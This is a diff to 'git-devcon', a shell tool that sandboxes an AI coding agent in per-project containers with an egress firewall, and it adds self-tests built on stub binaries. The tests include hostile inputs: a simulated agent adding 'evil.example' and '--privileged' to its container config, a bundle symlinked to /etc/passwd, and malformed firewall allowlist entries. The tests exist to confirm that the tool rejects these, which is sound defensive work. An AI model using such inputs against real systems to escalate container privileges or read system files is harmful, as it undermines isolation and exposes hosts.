   if printf '%s\n' "$EI" | grep -q 'first commit'; then ok "init on empty repo asks for a first commit"; else bad "init on empty repo message"; fi
+
+  info "-- container per project (docker/devcontainer stubs)"
+  export DCLOG="$T/dc.log"; mkdir -p "$T/dcbin"
+  cat > "$T/dcbin/devcontainer" <<'STUB'
+#!/bin/sh
+{ printf 'devcontainer'; for a in "$@"; do printf ' [%s]' "$a"; done; printf '\n'
+  echo "env CONFIG=$DEVCON_CONFIG_DIR CLONE=$DEVCON_CLONE IMAGE=$DEVCON_BASE_IMAGE VOL=$DEVCON_CLAUDE_VOLUME INBOX=$DEVCON_INBOX"; } >> "$DCLOG"
+case "$*" in *devcon-firewall*) exit "${STUB_FW_RC:-0}";; esac
+exit 0
+STUB
+  cat > "$T/dcbin/docker" <<'STUB'
+#!/bin/sh
+echo "docker $*" >> "$DCLOG"
+case "$1" in image) exit "${STUB_IMAGE_RC:-0}";; ps) echo c0ffee;; esac
+exit 0
+STUB
+  chmod +x "$T/dcbin"/*
+  echo 'x.example' >> "$P/.devcon/allowlist.txt"
+  RO=$(alr run 2>&1); git -C "$P" checkout -q -- .devcon
+  if printf '%s\n' "$RO" | grep -q 'uncommitted'; then ok "run refuses uncommitted .devcon/"; else bad "run refuses uncommitted .devcon/"; fi
+  rm -f "$DCLOG"; check "run"            alr run
+  check "run: config from the owner repo" grep -qF "[--config] [$P/.devcon/devcontainer.json]" "$DCLOG"
+  check "run: mounts .devcon/ of the owner repo" grep -qF "CONFIG=$P/.devcon " "$DCLOG"
+  check "run: workspace folder is not the clone" sh -c "grep -qF '[--workspace-folder] [$T/devcon/containers/proj]' '$DCLOG' && ! grep -qF '[--workspace-folder] [$T/devcon/projects' '$DCLOG'"
+  check "run: no git-root lookup by the CLI" grep -qF '[--mount-workspace-git-root=false]' "$DCLOG"
+  check "run: container labelled by project" grep -qF '[--id-label] [devcon.project=proj]' "$DCLOG"
+  check "run: base image of this version" grep -qF "IMAGE=git-devcon-base:$VERSION-v0" "$DCLOG"
+  check "run: per-project login volume by default" grep -qF 'VOL=git-devcon-claude-proj ' "$DCLOG"
+  check "run: per-project inbox" grep -qF "INBOX=$IN" "$DCLOG"
+  check "run: firewall applied before the agent" sh -c "f=\$(grep -n 'devcon-firewall' '$DCLOG' | head -1 | cut -d: -f1); a=\$(grep -n 'exec claude' '$DCLOG' | cut -d: -f1); test -n \"\$f\" -a -n \"\$a\" && test \"\$f\" -lt \"\$a\""
+  rm -f "$DCLOG"; check "run: DEVCON_LOGIN=shared" env DEVCON_LOGIN=shared bash -c "cd '$P' && PATH='$T/dcbin':\$PATH bash '$SELF' run"
+  check "run: shared login volume" grep -qF 'VOL=git-devcon-claude ' "$DCLOG"
+  rm -f "$DCLOG"; STUB_IMAGE_RC=1 alr run >/dev/null 2>&1
+  check "run: builds reference, then base from the overlay" sh -c "grep -qF 'docker build -t git-devcon-ref:v0' '$DCLOG' && grep -qF 'git-devcon-base:$VERSION-v0 --build-arg DEVCON_REF_IMAGE=git-devcon-ref:v0 $T/devcon/overlay' '$DCLOG'"
+  rm -f "$DCLOG"
+  checkno "run fails when the firewall fails" env STUB_FW_RC=1 bash -c "cd '$P' && PATH='$T/dcbin':\$PATH bash '$SELF' run"
+  checkno "run: agent NOT started after firewall failure" grep -q 'exec claude' "$DCLOG"
+  agent pull >/dev/null 2>&1
+  echo 'evil.example' >> "$C/.devcon/allowlist.txt"; echo '{"runArgs":["--privileged"]}' > "$C/.devcon/devcontainer.json"
+  rm -f "$DCLOG"; alr run >/dev/null 2>&1
+  check "run: agent's .devcon edit has no effect (owner copy used)" sh -c "! grep -qF '$C/.devcon' '$DCLOG' && ! grep -q evil.example '$P/.devcon/allowlist.txt'"
+  git -C "$C" checkout -q -- .devcon
+  rm -f "$DCLOG"; check "down"           alr down
+  check "down: stops the project's container" sh -c "grep -qF 'docker ps -a -q --filter label=devcon.project=proj' '$DCLOG' && grep -qx 'docker stop c0ffee' '$DCLOG'"
+  check "down --rm removes it"           sh -c "cd '$P' && PATH='$T/dcbin':\$PATH bash '$SELF' down --rm && grep -qx 'docker rm c0ffee' '$DCLOG'"
+  rm -f "$DCLOG"; check "shell"          alr shell
+  check "shell: same project container" grep -qF '[--id-label] [devcon.project=proj]' "$DCLOG"
+  mv "$OUT/proj.bundle" "$T/saved.bundle"; ln -s /etc/passwd "$OUT/proj.bundle"
+  RO=$(al in 2>&1); rm -f "$OUT/proj.bundle"; mv "$T/saved.bundle" "$OUT/proj.bundle"
+  if printf '%s\n' "$RO" | grep -q 'symlink'; then ok "in refuses a symlinked bundle"; else bad "in refuses a symlinked bundle"; fi
+
+  info "-- firewall overlay"
+  local FW="$T/fw" FB="$T/fwbin"
+  mkdir -p "$FW" "$FB"; write_overlay "$T/overlay"
+  printf '#!/bin/sh\necho "iptables $*" >> "%s/log"\n' "$FW" > "$FB/iptables"
+  printf '#!/bin/sh\necho "ipset $*" >> "%s/log"\n' "$FW" > "$FB/ipset"
+  cat > "$FB/dig" <<'STUB'
+#!/bin/sh
+case "$4" in
+  pypi.org|files.pythonhosted.org) echo "$4. 60 IN A 151.101.0.223";;
+  aws.amazon.com) echo "aws.amazon.com. 60 IN CNAME edge.example."; echo "edge.example. 60 IN A 18.0.0.1";;
+  *) exit 9;;
+esac
+STUB
+  printf '#!/bin/sh\necho ref >> "%s/log"\nexit ${REF_RC:-0}\n' "$FW" > "$FB/ref"
+  chmod +x "$FB"/*
+  fw() { rm -f "$FW/log" "$FW/ok"; env PATH="$FB:$PATH" SUDO_USER= DEVCON_FW_TEST=1 DEVCON_FW_REF="$FB/ref" \
+           DEVCON_FW_LISTS="$FW/base.txt $FW/proj.txt" DEVCON_FW_OK="$FW/ok" "$@" bash "$T/overlay/devcon-firewall"; }
+  printf 'pypi.org   # python\n' > "$FW/base.txt"
+  printf '# comment\n\nfiles.pythonhosted.org\r\naws.amazon.com' > "$FW/proj.txt"
+  check "firewall: allowlists applied"   fw
+  check "firewall: marker written"       test -f "$FW/ok"
+  check "firewall: reference runs first" test "$(head -1 "$FW/log")" = ref
+  check "firewall: shared CDN IP added twice with -exist" test "$(grep -c '^ipset -exist add allowed-domains 151.101.0.223$' "$FW/log")" = 2
+  check "firewall: CNAME target IP added" grep -qx 'ipset -exist add allowed-domains 18.0.0.1' "$FW/log"
+  local bad_line
+  for bad_line in '*.evil.example' '1.2.3.4' 'nx.example' 'a.example/../x'; do
+    printf 'pypi.org\n%s\n' "$bad_line" > "$FW/proj.txt"
+    checkno "firewall: rejects '$bad_line'" fw
+    check "firewall: '$bad_line' -> locked down, no marker" sh -c "grep -qx 'iptables -P OUTPUT DROP' '$FW/log' && test ! -e '$FW/ok'"
+  done
+  printf 'pypi.org\n' > "$FW/proj.txt"
+  checkno "firewall: reference failure fails" fw REF_RC=1
+  check "firewall: reference failure -> locked down, nothing added" sh -c "grep -qx 'iptables -P OUTPUT DROP' '$FW/log' && ! grep -q '^ipset' '$FW/log' && test ! -e '$FW/ok'"
+  fw SUDO_USER=agent >/dev/null 2>&1
+  check "firewall: test hook ignored under sudo" sh -c "! grep -q '^ref' '$FW/log' 2>/dev/null && test ! -e '$FW/ok'"
+  check "overlay: sudoers allows the script without arguments only" grep -qF '/usr/local/bin/devcon-firewall ""' "$T/overlay/Dockerfile"
 
   info "-- hostile agent clone"
   local h
@@ -410,7 +774,10 @@ cmd_selftest() {
     a=$c; [ "$c" = in ] && a="in --accept-risky"
     check "host: $c" al $a; nomark "host: $c ran no clone code"
   done
+  RO=$(alr run 2>&1)
+  if printf '%s\n' "$RO" | grep -q 'uncommitted'; then ok "run ignores an applied but uncommitted .devcon change"; else bad "run with uncommitted applied .devcon"; fi
   git -C "$P" merge --abort >/dev/null 2>&1
+  check "host: run" alr run; nomark "host: run ran no clone code"
 
   info "-- hostile bundles"
   local before after E blob sub tree cm
@@ -440,18 +807,20 @@ usage() {
   cat <<EOF
 git-devcon $VERSION   (also: git devcon <cmd>)
 
-  init                 once per project: agent clone + devcontainer; then prints info
-  run                  publish base, start container, 'devcon pull', start the agent
-  shell                bash inside the container, in /workspace
+  init                 once per project: agent clone + .devcon/ config in your repo; then prints info
+  run                  publish base, start this project's container (firewall checked), 'devcon pull', agent
+  shell                bash inside this project's container
+  down [--rm]          stop this project's container (--rm: also remove it; volumes are kept)
   in [--accept-risky]  take the agent's bundle (strict checks, risk scan) and put the changes in your
                        working tree, uncommitted; then: git commit --no-edit  or  git merge --abort
-  review               commits, stat, risk scan, full diff
+  review               commits, stat, risk scan, container config diff, full diff
   out                  publish $DEVCON_BASE for the agent (after you commit)
-  info                 paths, devcontainer version, how to enter, pending bundles
-  update-devcontainer  re-fetch .devcontainer from \$DEVCON_DC_REPO @ \$DEVCON_DC_TAG ($DEVCON_DC_TAG)
-  selftest             hostile-clone / hostile-bundle tests (git only)
+  info                 paths, images, this project's container, how to enter/stop, pending bundles
+  update-devcontainer  re-fetch .devcontainer from \$DEVCON_DC_REPO @ \$DEVCON_DC_TAG ($DEVCON_DC_TAG), rebuild base
+  selftest             hostile-clone / hostile-bundle / firewall / config tests (no docker needed)
 
 env: DEVCON_HOME DEVCON_BASE DEVCON_BRANCH DEVCON_AGENT_CMD DEVCON_DC_TAG DEVCON_DC_REPO DEVCON_MAX_BUNDLE_MB
+     DEVCON_LOGIN
 EOF
 }
 
@@ -459,12 +828,14 @@ case "${1:-help}" in
   init)   shift; cmd_init "$@";;
   run)    shift; cmd_run "$@";;
   shell)  shift; cmd_shell "$@";;
+  down)   shift; cmd_down "$@";;
   in)     shift; cmd_in "$@";;
   review) shift; cmd_review "$@";;
   merge)  die "'merge' is part of 'in' since 0.4: git-devcon in [--accept-risky]";;
   out)    shift; cmd_out "$@";;
   info)   shift; cmd_info "$@";;
-  update-devcontainer) shift; layout; dc_install;;
+  update-devcontainer) shift; layout; dc_install
+    if command -v docker >/dev/null 2>&1; then build_base; else info "docker not found: base image is built on the next run"; fi;;
   selftest) shift; cmd_selftest "$@";;
   version|--version) echo "git-devcon $VERSION";;
   help|-h|--help) usage;;
